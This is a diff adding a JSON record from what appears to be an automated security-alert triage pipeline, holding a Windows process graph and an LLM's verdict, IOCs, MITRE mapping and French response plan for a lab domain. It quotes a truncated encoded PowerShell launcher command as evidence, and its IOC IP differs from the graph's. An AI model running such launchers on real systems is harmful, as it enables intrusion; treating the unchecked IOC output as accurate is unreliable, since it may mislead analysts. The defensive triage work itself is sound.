+            "E8202",
+            "E8203",
+            "E8204",
+            "E8205",
+            "E8226",
+            "E8227",
+            "E8228",
+            "E8229",
+            "E8244",
+            "E8245",
+            "E8246",
+            "E8247",
+            "E8248",
+            "E8249",
+            "E8409",
+            "E8410",
+            "E8414",
+            "E8415",
+            "E8416",
+            "E8417",
+            "E8418",
+            "E8419",
+            "E8420",
+            "E8421",
+            "E8422",
+            "E8423",
+            "E8424",
+            "E8425",
+            "E8427",
+            "E8428",
+            "E8429",
+            "E8430",
+            "E8431",
+            "E8432",
+            "E8433",
+            "E8434",
+            "E8435",
+            "E8436",
+            "E8437",
+            "E8438",
+            "E8439",
+            "E8440",
+            "E8441",
+            "E8442",
+            "E8443",
+            "E8444",
+            "E8445",
+            "E8446",
+            "E8447",
+            "E8448",
+            "E8449",
+            "E8450",
+            "E8451",
+            "E8452",
+            "E8453",
+            "E8454",
+            "E8455",
+            "E8456",
+            "E8457",
+            "E8458",
+            "E8459",
+            "E8460",
+            "E8461"
+          ]
+        },
+        {
+          "id": "{b34bc01c-2271-5f69-5500-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": [
+            "E006",
+            "E007",
+            "E008",
+            "E009",
+            "E045",
+            "E046",
+            "E047",
+            "E048",
+            "E293",
+            "E294",
+            "E295",
+            "E296",
+            "E297",
+            "E298",
+            "E376",
+            "E377",
+            "E378",
+            "E379",
+            "E932",
+            "E933",
+            "E934",
+            "E935",
+            "E936",
+            "E937",
+            "E968",
+            "E969",
+            "E2321",
+            "E2322",
+            "E2323",
+            "E2324",
+            "E2325",
+            "E2326",
+            "E2327",
+            "E2328",
+            "E2329",
+            "E2330",
+            "E4614",
+            "E4615",
+            "E4616",
+            "E4617",
+            "E4618",
+            "E4619",
+            "E4620",
+            "E4621",
+            "E4622",
+            "E4623",
+            "E4624",
+            "E4625",
+            "E4626",
+            "E4627",
+            "E4628",
+            "E4629",
+            "E4630",
+            "E4631",
+            "E4632",
+            "E4633",
+            "E4634",
+            "E4635",
+            "E4636",
+            "E4637",
+            "E4638",
+            "E4639",
+            "E4640",
+            "E4641",
+            "E4642",
+            "E4643",
+            "E4644",
+            "E4658",
+            "E4686",
+            "E4687",
+            "E4688",
+            "E4689",
+            "E6164",
+            "E6165",
+            "E6166",
+            "E6167",
+            "E6169",
+            "E6170",
+            "E6171",
+            "E6172",
+            "E7173",
+            "E7174",
+            "E7175",
+            "E7176",
+            "E7666",
+            "E7667",
+            "E7668",
+            "E7669",
+            "E7670",
+            "E7671",
+            "E7672",
+            "E7673",
+            "E8175",
+            "E8176",
+            "E8177",
+            "E8178",
+            "E8179",
+            "E8180",
+            "E8181",
+            "E8182",
+            "E8199",
+            "E8200",
+            "E8201",
+            "E8202",
+            "E8203",
+            "E8204",
+            "E8205",
+            "E8226",
+            "E8227",
+            "E8228",
+            "E8229",
+            "E8244",
+            "E8245",
+            "E8246",
+            "E8247",
+            "E8248",
+            "E8249",
+            "E8409",
+            "E8410",
+            "E8414",
+            "E8415",
+            "E8416",
+            "E8417",
+            "E8418",
+            "E8419",
+            "E8420",
+            "E8421",
+            "E8422",
+            "E8423",
+            "E8424",
+            "E8425",
+            "E8427",
+            "E8428",
+            "E8429",
+            "E8430",
+            "E8431",
+            "E8432",
+            "E8433",
+            "E8434",
+            "E8435",
+            "E8436",
+            "E8437",
+            "E8438",
+            "E8439",
+            "E8440",
+            "E8441",
+            "E8442",
+            "E8443",
+            "E8444",
+            "E8445",
+            "E8446",
+            "E8447",
+            "E8448",
+            "E8449",
+            "E8450",
+            "E8451",
+            "E8452",
+            "E8453",
+            "E8454",
+            "E8455",
+            "E8456",
+            "E8457",
+            "E8458",
+            "E8459",
+            "E8460",
+            "E8461"
+          ]
+        },
+        {
+          "id": "host:mordordc.theshire.local",
+          "type": "host",
+          "label": "MORDORDC.theshire.local",
+          "badges": [],
+          "event_refs": []
+        },
+        {
+          "id": "mordordc.theshire.local:0x0:?",
+          "type": "process",
+          "label": "?",
+          "badges": [{ "verified": true, "technique": "T1078" }],
+          "event_refs": ["E258", "E5211", "E8050", "E8056", "E8059", "E8065", "E8088", "E8256"]
+        },
+        {
+          "id": "{b34bc01c-3031-5f69-6a01-000000000900}",
+          "type": "process",
+          "label": "whoami.exe",
+          "badges": [{ "verified": false, "technique": "T1059" }],
+          "event_refs": [
+            "E303",
+            "E304",
+            "E305",
+            "E306",
+            "E310",
+            "E315",
+            "E316",
+            "E317",
+            "E318",
+            "E319",
+            "E320",
+            "E321",
+            "E322",
+            "E323",
+            "E324",
+            "E325",
+            "E326",
+            "E327",
+            "E328",
+            "E329",
+            "E330",
+            "E331",
+            "E332",
+            "E333",
+            "E334",
+            "E335",
+            "E336",
+            "E337",
+            "E338",
+            "E361"
+          ]
+        },
+        {
+          "id": "{b34bc01c-22a3-5f69-9600-000000000900}",
+          "type": "process",
+          "label": "csrss.exe",
+          "badges": [],
+          "event_refs": ["E304"]
+        },
+        {
+          "id": "account:theshire\\pgustavo",
+          "type": "account",
+          "label": "THESHIRE\\pgustavo",
+          "badges": [{ "verified": true, "technique": "T1078" }],
+          "event_refs": ["E5209", "E5222"]
+        },
+        {
+          "id": "{b34bc01c-2f8f-5f69-5e01-000000000900}",
+          "type": "process",
+          "label": "conhost.exe",
+          "badges": [],
+          "event_refs": ["E317"]
+        },
+        {
+          "id": "file:c:\\windows\\prefetch\\whoami.exe-b8288e39.pf",
+          "type": "file",
+          "label": "WHOAMI.EXE-B8288E39.pf",
+          "badges": [],
+          "event_refs": ["E362"]
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": [
+            "E362",
+            "E4199",
+            "E4645",
+            "E4646",
+            "E4647",
+            "E4648",
+            "E4649",
+            "E4650",
+            "E4651",
+            "E4652",
+            "E4653",
+            "E4654",
+            "E4655",
+            "E4656",
+            "E4657",
+            "E4658",
+            "E4659",
+            "E4660",
+            "E4661",
+            "E4662",
+            "E4663",
+            "E4664",
+            "E4665",
+            "E4666",
+            "E4667",
+            "E4668",
+            "E4669",
+            "E4670",
+            "E4671",
+            "E4672",
+            "E4673",
+            "E4674",
+            "E4675",
+            "E4676",
+            "E4677",
+            "E4678",
+            "E4679",
+            "E4680",
+            "E4681",
+            "E4682",
+            "E4683",
+            "E4684",
+            "E4685"
+          ]
+        },
+        {
+          "id": "domain:workstation5",
+          "type": "domain",
+          "label": "WORKSTATION5",
+          "badges": [],
+          "event_refs": ["E375"]
+        },
+        {
+          "id": "{b34bc01c-3032-5f69-6b01-000000000900}",
+          "type": "process",
+          "label": "wmiprvse.exe",
+          "badges": [],
+          "event_refs": ["E396", "E400", "E430", "E4645"]
+        },
+        {
+          "id": "account:nt authority\\network service",
+          "type": "account",
+          "label": "NT AUTHORITY\\NETWORK SERVICE",
+          "badges": [],
+          "event_refs": []
+        },
+        {
+          "id": "ip:172.18.38.5",
+          "type": "ip",
+          "label": "172.18.38.5",
+          "badges": [],
+          "event_refs": ["E4195", "E4196"]
+        },
+        {
+          "id": "domain:mordordc.theshire.local",
+          "type": "domain",
+          "label": "MORDORDC.theshire.local",
+          "badges": [],
+          "event_refs": ["E4198"]
+        },
+        {
+          "id": "file:c:\\windows\\prefetch\\wmiprvse.exe-1628051c.pf",
+          "type": "file",
+          "label": "WMIPRVSE.EXE-1628051C.pf",
+          "badges": [],
+          "event_refs": ["E4199"]
+        },
+        {
+          "id": "{b34bc01c-226a-5f69-0c00-000000000900}",
+          "type": "process",
+          "label": "lsass.exe",
+          "badges": [],
+          "event_refs": ["E4646"]
+        },
+        {
+          "id": "{b34bc01c-22aa-5f69-a100-000000000900}",
+          "type": "process",
+          "label": "sihost.exe",
+          "badges": [],
+          "event_refs": ["E4647"]
+        },
+        {
+          "id": "{b34bc01c-230d-5f69-f800-000000000900}",
+          "type": "process",
+          "label": "WindowsInternal.ComposableShell.Experiences.TextInput.InputApp.exe",
+          "badges": [],
+          "event_refs": ["E4648"]
+        },
+        {
+          "id": "{b34bc01c-22f6-5f69-f600-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4649"]
+        },
+        {
+          "id": "{b34bc01c-2270-5f69-3a00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4650"]
+        },
+        {
+          "id": "{b34bc01c-22ad-5f69-b200-000000000900}",
+          "type": "process",
+          "label": "ctfmon.exe",
+          "badges": [],
+          "event_refs": ["E4651"]
+        },
+        {
+          "id": "{b34bc01c-22ac-5f69-b100-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4652"]
+        },
+        {
+          "id": "{b34bc01c-22a4-5f69-9a00-000000000900}",
+          "type": "process",
+          "label": "fontdrvhost.exe",
+          "badges": [],
+          "event_refs": ["E4653"]
+        },
+        {
+          "id": "{b34bc01c-22a4-5f69-9900-000000000900}",
+          "type": "process",
+          "label": "dwm.exe",
+          "badges": [],
+          "event_refs": ["E4654"]
+        },
+        {
+          "id": "{b34bc01c-229c-5f69-9100-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4655"]
+        },
+        {
+          "id": "{b34bc01c-2285-5f69-8000-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4656"]
+        },
+        {
+          "id": "{b34bc01c-2272-5f69-5700-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4657"]
+        },
+        {
+          "id": "{b34bc01c-2271-5f69-5100-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4659"]
+        },
+        {
+          "id": "{b34bc01c-2271-5f69-4a00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4660"]
+        },
+        {
+          "id": "{b34bc01c-2271-5f69-4800-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4661"]
+        },
+        {
+          "id": "{b34bc01c-2270-5f69-4000-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4662"]
+        },
+        {
+          "id": "{b34bc01c-2270-5f69-3e00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4663"]
+        },
+        {
+          "id": "{b34bc01c-2270-5f69-3d00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4664"]
+        },
+        {
+          "id": "{b34bc01c-2270-5f69-3c00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4665"]
+        },
+        {
+          "id": "{b34bc01c-2270-5f69-3b00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4666"]
+        },
+        {
+          "id": "{b34bc01c-2270-5f69-3900-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4667"]
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-3400-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4668"]
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-3300-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4669"]
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2f00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4670"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-2d00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4671"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-2b00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4672"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-2700-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4673"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-2200-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4674"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-2100-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4675"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-1f00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4676"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-1e00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4677"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-1c00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4678"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-1b00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4679"]
+        },
+        {
+          "id": "{b34bc01c-226c-5f69-1a00-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4680"]
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-1600-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4681"]
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-1400-000000000900}",
+          "type": "process",
+          "label": "dwm.exe",
+          "badges": [],
+          "event_refs": ["E4682"]
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-1100-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": ["E4683"]
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-0f00-000000000900}",
+          "type": "process",
+          "label": "fontdrvhost.exe",
+          "badges": [],
+          "event_refs": ["E4684"]
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-0e00-000000000900}",
+          "type": "process",
+          "label": "fontdrvhost.exe",
+          "badges": [],
+          "event_refs": ["E4685"]
+        }
+      ],
+      "main_path": [
+        "{b34bc01c-2f95-5f69-5f01-000000000900}",
+        "{b34bc01c-3031-5f69-6a01-000000000900}"
+      ]
+    },
+    "model": "openai/gpt-oss-20b",
+    "output": {
+      "ioas": [
+        { "behavior": "Execution of encoded PowerShell command", "related_ttp": "T1059.001" },
+        { "behavior": "Privilege escalation via event 4672", "related_ttp": "T1068" }
+      ],
+      "iocs": {
+        "fqdn": [],
+        "ipv4": ["172.18.39.5"],
+        "urls": [],
+        "file_hashes_sha256": ["A8A4C4719113B071BB50D67F6E12C188B92C70EEAFDFCD6F5DA69B6AAA99A7FD"]
+      },
+      "scope": {
+        "blast_radius": "Local network",
+        "affected_hosts": ["WORKSTATION5.theshire.local", "MORDORDC.theshire.local"],
+        "affected_accounts": ["THESHIRE\\pgustavo"]
+      },
+      "triage": {
+        "verdict": "TP",
+        "priority": "P1",
+        "severity": "High",
+        "escalation": {
+          "reason": "Suspicious PowerShell activity with encoded command and privileged logon",
+          "required": true
+        },
+        "confidence_score": 0.92
+      },
+      "timeline": [
+        {
+          "action": "File access",
+          "event_ref": "E297",
+          "timestamp": "2020-09-21T22:58:57.771Z",
+          "event_code": "10"
+        },
+        {
+          "action": "Command execution",
+          "event_ref": "E303",
+          "timestamp": "2020-09-21T22:58:57.802Z",
+          "event_code": "10"
+        },
+        {
+          "action": "Process start",
+          "event_ref": "E310",
+          "timestamp": "2020-09-21T22:58:57.805Z",
+          "event_code": "1"
+        },
+        {
+          "action": "DNS query",
+          "event_ref": "E375",
+          "timestamp": "2020-09-21T22:58:57.880Z",
+          "event_code": "22"
+        },
+        {
+          "action": "Prefetch creation",
+          "event_ref": "E4199",
+          "timestamp": "2020-09-21T22:59:08.817Z",
+          "event_code": "11"
+        },
+        {
+          "action": "Process access",
+          "event_ref": "E4645",
+          "timestamp": "2020-09-21T22:59:14.521Z",
+          "event_code": "10"
+        },
+        {
+          "action": "Privilege escalation",
+          "event_ref": "E5209",
+          "timestamp": "2020-09-21T22:59:14.904Z",
+          "event_code": "4672"
+        },
+        {
+          "action": "Logon",
+          "event_ref": "E5211",
+          "timestamp": "2020-09-21T22:59:14.904Z",
+          "event_code": "4624"
+        },
+        {
+          "action": "Object access",
+          "event_ref": "E5222",
+          "timestamp": "2020-09-21T22:59:14.904Z",
+          "event_code": "4662"
+        }
+      ],
+      "references": [
+        { "id": "MITRE_T1059", "type": "mitre", "title": "Command and Scripting Interpreter" },
+        { "id": "MITRE_T1078", "type": "mitre", "title": "Valid Accounts" }
+      ],
+      "observables": {
+        "command_lines": [
+          { "value": "\"C:\\\\windows\\\\system32\\\\whoami.exe\" /user", "event_ref": "E310" },
+          {
+            "value": "\"C:\\\\windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\" -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAcwBpAE8ATgBUAEEAQgBMAGUALgBQAFMAVgBlAHIAUwBJAE8ATgAuAE0AQQBKAG8AUgAgAC0ARwBFACAAMwApAHsAJABDADMAMgAyAD0AWwByAGUAZgBdAC4AQQBzAHMARQBNAEIAbABZAC4ARwBlAHQAVAB5AHAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbmFhZ2U...",
+            "event_ref": "E310"
+          }
+        ]
+      },
+      "ttp_mapping": [
+        {
+          "tactic": "Execution",
+          "evidence": [
+            {
+              "field": "CommandLine",
+              "value": "\"C:\\\\windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\" -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAcwBpAE8ATgBUAEEAQgBMAGUALgBQAFMAVgBlAHIAUwBJAE8ATgAuAE0AQQBKAG8AUgAgAC0ARwBFACAAMwApAHsAJABDADMAMgAyAD0AWwByAGUAZgBdAC4AQQBzAHMARQBNAEIAbABZAC4ARwBlAHQAVAB5AHAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbmFhZ2U...",
+              "event_ref": "E310",
+              "explanation": "Encodage base64 d’un script PowerShell, typique d’une exécution malveillante"
+            }
+          ],
+          "technique": "Command and Scripting Interpreter",
+          "technique_id": "T1059"
+        },
+        {
+          "tactic": "Privilege Escalation",
+          "evidence": [
+            {
+              "field": "SubjectUserName",
+              "value": "pgustavo",
+              "event_ref": "E5209",
+              "explanation": "Logon réseau avec privilèges élevés via event 4672"
+            },
+            {
+              "field": "LogonType",
+              "value": "3",
+              "event_ref": "E5211",
+              "explanation": "Logon réseau, source distante"
+            }
+          ],
+          "technique": "Valid Accounts",
+          "technique_id": "T1078"
+        }
+      ],
+      "response_actions": {
+        "recovery": [
+          "Restaurer les comptes à partir de sauvegardes et réinitialiser les mots de passe"
+        ],
+        "containment": ["Isoler WORKSTATION5 et MORDORDC du réseau"],
+        "eradication": ["Supprimer le script encodé et nettoyer les préfetch"],
+        "detection_engineering": [
+          "Mettre en place un IDS pour surveiller les commandes PowerShell encodées"
+        ]
+      },
+      "attack_hypotheses": [
+        {
+          "hypothesis": "Exploitation d’un compte légitime pour exécuter un script PowerShell encodé et obtenir des privilèges élevés",
+          "likelihood": "High"
+        }
+      ],
+      "executive_summary": "Le 21 septembre 2020, un utilisateur légitime (THESHIRE\\pgustavo) a exécuté un script PowerShell encodé depuis WORKSTATION5, déclenchant une série d’appels système et d’accès privilégiés. Les logs indiquent un logon réseau (type 3) depuis l’adresse IP 172.18.39.5, suivi d’une élévation de privilèges via l’événement 4672. L’activité est cohérente avec une exploitation d’un compte légitime pour exécuter du code malveillant, justifiant une classification TP (True Positive)."
+    },
+    "case_id": "3263598b-3f79-4617-b055-7e73517c71d5",
+    "clipped": {},
+    "metrics": {
+      "attempts": 1,
+      "from_cache": false,
+      "rag_tokens": 0,
+      "prompt_hash": "a48d98f5ded5495f19efa498deaec513c2a75f12b63bbb76153aa6d14d51314c",
+      "cached_tokens": 0,
+      "prompt_tokens": 3373,
+      "context_chunks": 0,
+      "llm_latency_ms": 2321,
+      "embedding_tokens": 0,
+      "reasoning_tokens": 38,
+      "total_latency_ms": 4212,
+      "completion_tokens": 1426,
+      "server_latency_ms": 1689,
+      "cost_usd_equivalent": 0.000680775,
+      "embedding_from_cache": null
+    },
+    "kill_chain": { "T1059": "Exploitation", "T1078": "Exploitation" },
+    "alert_source": "Sigma : 3 règles déclenchées",
+    "process_tree": [
+      {
+        "id": "{b34bc01c-2f95-5f69-5f01-000000000900}",
+        "label": "powershell.exe",
+        "badges": [],
+        "children": [
+          {
+            "id": "{b34bc01c-3031-5f69-6a01-000000000900}",
+            "label": "whoami.exe",
+            "badges": [{ "verified": false, "technique": "T1059" }],
+            "children": [],
+            "event_refs": [
+              "E303",
+              "E304",
+              "E305",
+              "E306",
+              "E310",
+              "E315",
+              "E316",
+              "E317",
+              "E318",
+              "E319",
+              "E320",
+              "E321",
+              "E322",
+              "E323",
+              "E324",
+              "E325",
+              "E326",
+              "E327",
+              "E328",
+              "E329",
+              "E330",
+              "E331",
+              "E332",
+              "E333",
+              "E334",
+              "E335",
+              "E336",
+              "E337",
+              "E338",
+              "E361"
+            ]
+          }
+        ],
+        "event_refs": [
+          "E005",
+          "E030",
+          "E044",
+          "E218",
+          "E289",
+          "E290",
+          "E291",
+          "E292",
+          "E299",
+          "E300",
+          "E301",
+          "E302",
+          "E303",
+          "E363",
+          "E364",
+          "E365",
+          "E375",
+          "E381",
+          "E382",
+          "E2320",
+          "E4171",
+          "E4172",
+          "E4173",
+          "E4174",
+          "E4175",
+          "E4176",
+          "E4177",
+          "E4178",
+          "E4179",
+          "E4180",
+          "E4181",
+          "E4182",
+          "E4183",
+          "E4184",
+          "E4185",
+          "E4186",
+          "E4187",
+          "E4190",
+          "E4191",
+          "E4192",
+          "E4194",
+          "E4195",
+          "E4196",
+          "E4198",
+          "E4611",
+          "E4612",
+          "E4613",
+          "E6163",
+          "E7172",
+          "E7665",
+          "E8174",
+          "E8198",
+          "E8225",
+          "E8243"
+        ]
+      },
+      {
+        "id": "{b34bc01c-226b-5f69-1000-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [
+          {
+            "id": "{b34bc01c-3032-5f69-6b01-000000000900}",
+            "label": "wmiprvse.exe",
+            "badges": [],
+            "children": [],
+            "event_refs": ["E396", "E400", "E430", "E4645"]
+          }
+        ],
+        "event_refs": [
+          "E006",
+          "E007",
+          "E008",
+          "E009",
+          "E045",
+          "E046",
+          "E047",
+          "E048",
+          "E293",
+          "E294",
+          "E295",
+          "E296",
+          "E297",
+          "E298",
+          "E376",
+          "E377",
+          "E378",
+          "E379",
+          "E396",
+          "E430",
+          "E932",
+          "E933",
+          "E934",
+          "E935",
+          "E936",
+          "E937",
+          "E968",
+          "E969",
+          "E2321",
+          "E2322",
+          "E2323",
+          "E2324",
+          "E2325",
+          "E2326",
+          "E2327",
+          "E2328",
+          "E2329",
+          "E2330",
+          "E4614",
+          "E4615",
+          "E4616",
+          "E4617",
+          "E4618",
+          "E4619",
+          "E4620",
+          "E4621",
+          "E4622",
+          "E4623",
+          "E4624",
+          "E4625",
+          "E4626",
+          "E4627",
+          "E4628",
+          "E4629",
+          "E4630",
+          "E4631",
+          "E4632",
+          "E4633",
+          "E4634",
+          "E4635",
+          "E4636",
+          "E4637",
+          "E4638",
+          "E4639",
+          "E4640",
+          "E4641",
+          "E4642",
+          "E4643",
+          "E4644",
+          "E4686",
+          "E4687",
+          "E4688",
+          "E4689",
+          "E6164",
+          "E6165",
+          "E6166",
+          "E6167",
+          "E6169",
+          "E6170",
+          "E6171",
+          "E6172",
+          "E7173",
+          "E7174",
+          "E7175",
+          "E7176",
+          "E7666",
+          "E7667",
+          "E7668",
+          "E7669",
+          "E7670",
+          "E7671",
+          "E7672",
+          "E7673",
+          "E8175",
+          "E8176",
+          "E8177",
+          "E8178",
+          "E8179",
+          "E8180",
+          "E8181",
+          "E8182",
+          "E8199",
+          "E8200",
+          "E8201",
+          "E8202",
+          "E8203",
+          "E8204",
+          "E8205",
+          "E8226",
+          "E8227",
+          "E8228",
+          "E8229",
+          "E8244",
+          "E8245",
+          "E8246",
+          "E8247",
+          "E8248",
+          "E8249",
+          "E8409",
+          "E8410",
+          "E8414",
+          "E8415",
+          "E8416",
+          "E8417",
+          "E8418",
+          "E8419",
+          "E8420",
+          "E8421",
+          "E8422",
+          "E8423",
+          "E8424",
+          "E8425",
+          "E8427",
+          "E8428",
+          "E8429",
+          "E8430",
+          "E8431",
+          "E8432",
+          "E8433",
+          "E8434",
+          "E8435",
+          "E8436",
+          "E8437",
+          "E8438",
+          "E8439",
+          "E8440",
+          "E8441",
+          "E8442",
+          "E8443",
+          "E8444",
+          "E8445",
+          "E8446",
+          "E8447",
+          "E8448",
+          "E8449",
+          "E8450",
+          "E8451",
+          "E8452",
+          "E8453",
+          "E8454",
+          "E8455",
+          "E8456",
+          "E8457",
+          "E8458",
+          "E8459",
+          "E8460",
+          "E8461"
+        ]
+      },
+      {
+        "id": "{b34bc01c-2271-5f69-5500-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": [
+          "E006",
+          "E007",
+          "E008",
+          "E009",
+          "E045",
+          "E046",
+          "E047",
+          "E048",
+          "E293",
+          "E294",
+          "E295",
+          "E296",
+          "E297",
+          "E298",
+          "E376",
+          "E377",
+          "E378",
+          "E379",
+          "E932",
+          "E933",
+          "E934",
+          "E935",
+          "E936",
+          "E937",
+          "E968",
+          "E969",
+          "E2321",
+          "E2322",
+          "E2323",
+          "E2324",
+          "E2325",
+          "E2326",
+          "E2327",
+          "E2328",
+          "E2329",
+          "E2330",
+          "E4614",
+          "E4615",
+          "E4616",
+          "E4617",
+          "E4618",
+          "E4619",
+          "E4620",
+          "E4621",
+          "E4622",
+          "E4623",
+          "E4624",
+          "E4625",
+          "E4626",
+          "E4627",
+          "E4628",
+          "E4629",
+          "E4630",
+          "E4631",
+          "E4632",
+          "E4633",
+          "E4634",
+          "E4635",
+          "E4636",
+          "E4637",
+          "E4638",
+          "E4639",
+          "E4640",
+          "E4641",
+          "E4642",
+          "E4643",
+          "E4644",
+          "E4658",
+          "E4686",
+          "E4687",
+          "E4688",
+          "E4689",
+          "E6164",
+          "E6165",
+          "E6166",
+          "E6167",
+          "E6169",
+          "E6170",
+          "E6171",
+          "E6172",
+          "E7173",
+          "E7174",
+          "E7175",
+          "E7176",
+          "E7666",
+          "E7667",
+          "E7668",
+          "E7669",
+          "E7670",
+          "E7671",
+          "E7672",
+          "E7673",
+          "E8175",
+          "E8176",
+          "E8177",
+          "E8178",
+          "E8179",
+          "E8180",
+          "E8181",
+          "E8182",
+          "E8199",
+          "E8200",
+          "E8201",
+          "E8202",
+          "E8203",
+          "E8204",
+          "E8205",
+          "E8226",
+          "E8227",
+          "E8228",
+          "E8229",
+          "E8244",
+          "E8245",
+          "E8246",
+          "E8247",
+          "E8248",
+          "E8249",
+          "E8409",
+          "E8410",
+          "E8414",
+          "E8415",
+          "E8416",
+          "E8417",
+          "E8418",
+          "E8419",
+          "E8420",
+          "E8421",
+          "E8422",
+          "E8423",
+          "E8424",
+          "E8425",
+          "E8427",
+          "E8428",
+          "E8429",
+          "E8430",
+          "E8431",
+          "E8432",
+          "E8433",
+          "E8434",
+          "E8435",
+          "E8436",
+          "E8437",
+          "E8438",
+          "E8439",
+          "E8440",
+          "E8441",
+          "E8442",
+          "E8443",
+          "E8444",
+          "E8445",
+          "E8446",
+          "E8447",
+          "E8448",
+          "E8449",
+          "E8450",
+          "E8451",
+          "E8452",
+          "E8453",
+          "E8454",
+          "E8455",
+          "E8456",
+          "E8457",
+          "E8458",
+          "E8459",
+          "E8460",
+          "E8461"
+        ]
+      },
+      {
+        "id": "mordordc.theshire.local:0x0:?",
+        "label": "?",
+        "badges": [{ "verified": true, "technique": "T1078" }],
+        "children": [],
+        "event_refs": ["E258", "E5211", "E8050", "E8056", "E8059", "E8065", "E8088", "E8256"]
+      },
+      {
+        "id": "{b34bc01c-22a3-5f69-9600-000000000900}",
+        "label": "csrss.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E304"]
+      },
+      {
+        "id": "{b34bc01c-2f8f-5f69-5e01-000000000900}",
+        "label": "conhost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E317"]
+      },
+      {
+        "id": "{b34bc01c-226f-5f69-2e00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": [
+          "E362",
+          "E4199",
+          "E4645",
+          "E4646",
+          "E4647",
+          "E4648",
+          "E4649",
+          "E4650",
+          "E4651",
+          "E4652",
+          "E4653",
+          "E4654",
+          "E4655",
+          "E4656",
+          "E4657",
+          "E4658",
+          "E4659",
+          "E4660",
+          "E4661",
+          "E4662",
+          "E4663",
+          "E4664",
+          "E4665",
+          "E4666",
+          "E4667",
+          "E4668",
+          "E4669",
+          "E4670",
+          "E4671",
+          "E4672",
+          "E4673",
+          "E4674",
+          "E4675",
+          "E4676",
+          "E4677",
+          "E4678",
+          "E4679",
+          "E4680",
+          "E4681",
+          "E4682",
+          "E4683",
+          "E4684",
+          "E4685"
+        ]
+      },
+      {
+        "id": "{b34bc01c-226a-5f69-0c00-000000000900}",
+        "label": "lsass.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4646"]
+      },
+      {
+        "id": "{b34bc01c-22aa-5f69-a100-000000000900}",
